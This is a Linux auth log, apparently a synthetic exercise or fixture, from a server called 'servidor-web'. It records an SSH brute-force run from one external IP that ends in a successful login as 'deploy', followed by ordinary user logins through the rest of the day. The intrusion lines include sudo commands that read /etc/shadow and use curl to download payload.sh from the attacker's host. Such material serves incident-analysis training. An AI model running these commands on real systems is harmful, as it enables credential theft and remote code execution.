+Dec 26 02:38:40 servidor-web sshd[2305]: Failed password for deploy from 185.220.101.47 port 61978 ssh2
+Dec 26 02:38:54 servidor-web sshd[2298]: Failed password for deploy from 185.220.101.47 port 64971 ssh2
+Dec 26 02:38:57 servidor-web sshd[2325]: Invalid user postgres from 185.220.101.47 port 31897
+Dec 26 02:38:58 servidor-web sshd[2332]: Failed password for invalid user postgres from 185.220.101.47 port 51258 ssh2
+Dec 26 02:39:05 servidor-web sshd[2347]: Invalid user ubuntu from 185.220.101.47 port 55070
+Dec 26 02:39:06 servidor-web sshd[2351]: Failed password for invalid user ubuntu from 185.220.101.47 port 45783 ssh2
+Dec 26 02:39:09 servidor-web sshd[2340]: Failed password for backup from 185.220.101.47 port 46003 ssh2
+Dec 26 02:39:09 servidor-web sshd[2355]: Invalid user ftpuser from 185.220.101.47 port 45216
+Dec 26 02:39:10 servidor-web sshd[2359]: Failed password for invalid user ftpuser from 185.220.101.47 port 46644 ssh2
+Dec 26 02:39:10 servidor-web sshd[2373]: Failed password for user from 185.220.101.47 port 34840 ssh2
+Dec 26 02:39:18 servidor-web sshd[2335]: Failed password for admin from 185.220.101.47 port 53492 ssh2
+Dec 26 02:39:36 servidor-web sshd[2342]: Failed password for backup from 185.220.101.47 port 41800 ssh2
+Dec 26 02:39:42 servidor-web sshd[2366]: Invalid user postgres from 185.220.101.47 port 30615
+Dec 26 02:39:43 servidor-web sshd[2369]: Failed password for invalid user postgres from 185.220.101.47 port 60490 ssh2
+Dec 26 02:40:01 servidor-web sshd[2405]: Invalid user postgres from 185.220.101.47 port 55939
+Dec 26 02:40:02 servidor-web sshd[2410]: Failed password for invalid user postgres from 185.220.101.47 port 30530 ssh2
+Dec 26 02:40:12 servidor-web sshd[2390]: Invalid user postgres from 185.220.101.47 port 55211
+Dec 26 02:40:13 servidor-web sshd[2391]: Failed password for invalid user postgres from 185.220.101.47 port 61667 ssh2
+Dec 26 02:40:24 servidor-web sshd[2396]: Invalid user oracle from 185.220.101.47 port 53524
+Dec 26 02:40:25 servidor-web sshd[2402]: Failed password for invalid user oracle from 185.220.101.47 port 49390 ssh2
+Dec 26 02:40:37 servidor-web sshd[2379]: Failed password for deploy from 185.220.101.47 port 49605 ssh2
+Dec 26 02:40:44 servidor-web sshd[2383]: Failed password for backup from 185.220.101.47 port 46390 ssh2
+Dec 26 02:40:49 servidor-web sshd[2422]: Invalid user postgres from 185.220.101.47 port 45081
+Dec 26 02:40:50 servidor-web sshd[2424]: Failed password for invalid user postgres from 185.220.101.47 port 53089 ssh2
+Dec 26 02:40:58 servidor-web sshd[2417]: Failed password for admin from 185.220.101.47 port 62553 ssh2
+Dec 26 02:41:02 servidor-web sshd[2445]: Invalid user test from 185.220.101.47 port 53911
+Dec 26 02:41:03 servidor-web sshd[2446]: Failed password for invalid user test from 185.220.101.47 port 38612 ssh2
+Dec 26 02:41:16 servidor-web sshd[2469]: Invalid user ubuntu from 185.220.101.47 port 61578
+Dec 26 02:41:17 servidor-web sshd[2475]: Failed password for invalid user ubuntu from 185.220.101.47 port 49342 ssh2
+Dec 26 02:41:20 servidor-web sshd[2448]: Invalid user postgres from 185.220.101.47 port 57230
+Dec 26 02:41:21 servidor-web sshd[2450]: Failed password for invalid user postgres from 185.220.101.47 port 43159 ssh2
+Dec 26 02:41:39 servidor-web sshd[2430]: Invalid user oracle from 185.220.101.47 port 46425
+Dec 26 02:41:40 servidor-web sshd[2436]: Failed password for invalid user oracle from 185.220.101.47 port 38963 ssh2
+Dec 26 02:41:56 servidor-web sshd[2455]: Failed password for user from 185.220.101.47 port 53976 ssh2
+Dec 26 02:41:57 servidor-web sshd[2439]: Failed password for root from 185.220.101.47 port 32583 ssh2
+Dec 26 02:41:58 servidor-web sshd[2462]: Failed password for user from 185.220.101.47 port 47860 ssh2
+Dec 26 02:42:00 servidor-web sshd[2492]: Failed password for backup from 185.220.101.47 port 47331 ssh2
+Dec 26 02:42:09 servidor-web sshd[2486]: Failed password for root from 185.220.101.47 port 44785 ssh2
+Dec 26 02:42:29 servidor-web sshd[2498]: Failed password for root from 185.220.101.47 port 54155 ssh2
+Dec 26 02:42:30 servidor-web sshd[2511]: Invalid user oracle from 185.220.101.47 port 31640
+Dec 26 02:42:31 servidor-web sshd[2516]: Failed password for invalid user oracle from 185.220.101.47 port 51496 ssh2
+Dec 26 02:42:37 servidor-web sshd[2505]: Invalid user postgres from 185.220.101.47 port 54970
+Dec 26 02:42:38 servidor-web sshd[2506]: Failed password for invalid user postgres from 185.220.101.47 port 54344 ssh2
+Dec 26 02:42:51 servidor-web sshd[2479]: Failed password for deploy from 185.220.101.47 port 37547 ssh2
+Dec 26 02:42:54 servidor-web sshd[2487]: Failed password for backup from 185.220.101.47 port 53971 ssh2
+Dec 26 02:43:15 servidor-web sshd[2535]: Failed password for root from 185.220.101.47 port 38890 ssh2
+Dec 26 02:43:19 servidor-web sshd[2531]: Failed password for admin from 185.220.101.47 port 62284 ssh2
+Dec 26 02:43:41 servidor-web sshd[2522]: Invalid user oracle from 185.220.101.47 port 34142
+Dec 26 02:43:41 servidor-web sshd[2529]: Invalid user postgres from 185.220.101.47 port 56758
+Dec 26 02:43:42 servidor-web sshd[2528]: Failed password for invalid user oracle from 185.220.101.47 port 60426 ssh2
+Dec 26 02:43:42 servidor-web sshd[2530]: Failed password for invalid user postgres from 185.220.101.47 port 39160 ssh2
+Dec 26 02:47:12 servidor-web sshd[2539]: Accepted password for deploy from 185.220.101.47 port 51234 ssh2
+Dec 26 02:47:13 servidor-web sshd[2542]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Dec 26 02:49:03 servidor-web sshd[2548]: deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/id
+Dec 26 02:49:40 servidor-web sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Dec 26 02:51:17 servidor-web sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl http://185.220.101.47:8080/payload.sh -o /tmp/payload.sh
+Dec 26 03:02:55 servidor-web sshd[2210]: Disconnected from user deploy 185.220.101.47 port 51234
+Dec 26 07:35:17 servidor-web sshd[1017]: Accepted password for joao.santos from 192.168.1.15 port 57856 ssh2
+Dec 26 07:37:27 servidor-web sshd[1008]: Failed password for rodolfo from 192.168.1.15 port 43070 ssh2
+Dec 26 07:37:32 servidor-web sshd[1013]: Accepted password for rodolfo from 192.168.1.15 port 47623 ssh2
+Dec 26 07:47:22 servidor-web sshd[1006]: Accepted password for rodolfo from 192.168.1.15 port 44572 ssh2
+Dec 26 08:51:55 servidor-web sshd[1023]: Failed password for maria.silva from 192.168.1.30 port 45231 ssh2
+Dec 26 08:51:59 servidor-web sshd[1026]: Accepted password for maria.silva from 192.168.1.30 port 53848 ssh2
+Dec 26 09:48:21 servidor-web sshd[1027]: Failed password for agatha from 192.168.1.22 port 52449 ssh2
+Dec 26 09:48:26 servidor-web sshd[1034]: Accepted password for agatha from 192.168.1.22 port 51763 ssh2
+Dec 26 09:51:07 servidor-web sshd[1035]: Accepted password for admin from 192.168.1.30 port 57571 ssh2
+Dec 26 10:02:47 servidor-web sshd[1041]: Accepted password for agatha from 192.168.1.15 port 49482 ssh2
+Dec 26 10:53:45 servidor-web sshd[1040]: Accepted password for rodolfo from 192.168.1.30 port 51850 ssh2
+Dec 26 11:17:34 servidor-web sshd[1043]: Accepted password for rodolfo from 187.44.120.8 port 51954 ssh2
+Dec 26 12:10:34 servidor-web sshd[1050]: Accepted password for agatha from 192.168.1.22 port 58250 ssh2
+Dec 26 12:42:22 servidor-web sshd[1048]: Accepted password for admin from 192.168.1.22 port 42339 ssh2
+Dec 26 13:13:46 servidor-web sshd[1057]: Accepted password for agatha from 192.168.1.30 port 55035 ssh2
+Dec 26 13:14:52 servidor-web sshd[1054]: Failed password for admin from 192.168.1.15 port 50336 ssh2
+Dec 26 13:14:57 servidor-web sshd[1055]: Accepted password for admin from 192.168.1.15 port 48773 ssh2
+Dec 26 13:15:52 servidor-web sshd[1063]: Accepted password for admin from 192.168.1.22 port 48609 ssh2
+Dec 26 14:23:19 servidor-web sshd[1068]: Accepted password for maria.silva from 187.44.120.8 port 44532 ssh2
+Dec 26 14:38:09 servidor-web sshd[1078]: Accepted password for agatha from 187.44.120.8 port 59526 ssh2
+Dec 26 14:48:08 servidor-web sshd[1074]: Accepted password for maria.silva from 192.168.1.15 port 45008 ssh2
+Dec 26 15:18:32 servidor-web sshd[1098]: Accepted password for admin from 192.168.1.15 port 40106 ssh2
+Dec 26 15:32:58 servidor-web sshd[1105]: Failed password for admin from 192.168.1.22 port 49779 ssh2
+Dec 26 15:32:59 servidor-web sshd[1110]: Accepted password for admin from 192.168.1.22 port 56635 ssh2
+Dec 26 15:43:46 servidor-web sshd[1085]: Failed password for admin from 192.168.1.15 port 57595 ssh2
+Dec 26 15:43:51 servidor-web sshd[1092]: Accepted password for admin from 192.168.1.15 port 48743 ssh2
+Dec 26 16:48:15 servidor-web sshd[1111]: Accepted password for agatha from 192.168.1.30 port 57378 ssh2
+Dec 26 17:01:12 servidor-web sshd[1113]: Accepted password for admin from 187.44.120.8 port 50076 ssh2
+Dec 26 17:48:39 servidor-web sshd[1125]: Accepted password for maria.silva from 192.168.1.15 port 44207 ssh2
+Dec 26 17:56:41 servidor-web sshd[1119]: Accepted password for rodolfo from 192.168.1.22 port 42806 ssh2
+Dec 26 18:16:38 servidor-web sshd[1127]: Accepted password for joao.santos from 192.168.1.22 port 53865 ssh2
+Dec 26 18:45:24 servidor-web sshd[1131]: Accepted password for joao.santos from 192.168.1.22 port 52236 ssh2
+Dec 26 19:00:09 servidor-web sshd[1140]: Accepted password for joao.santos from 192.168.1.22 port 41929 ssh2
+Dec 26 19:15:14 servidor-web sshd[1136]: Failed password for maria.silva from 192.168.1.15 port 40689 ssh2
+Dec 26 19:15:19 servidor-web sshd[1138]: Accepted password for maria.silva from 192.168.1.15 port 58150 ssh2
+Dec 26 19:55:21 servidor-web sshd[1143]: Failed password for rodolfo from 192.168.1.15 port 47798 ssh2
+Dec 26 19:55:26 servidor-web sshd[1145]: Accepted password for rodolfo from 192.168.1.15 port 55906 ssh2
+Dec 26 20:03:30 servidor-web sshd[1153]: Accepted password for rodolfo from 192.168.1.15 port 43580 ssh2
+Dec 26 20:15:55 servidor-web sshd[1147]: Accepted password for agatha from 187.44.120.8 port 53338 ssh2
+Dec 26 20:42:32 servidor-web sshd[1151]: Accepted password for rodolfo from 192.168.1.15 port 53470 ssh2
+Dec 26 21:08:32 servidor-web sshd[1155]: Accepted password for agatha from 187.44.120.8 port 55159 ssh2
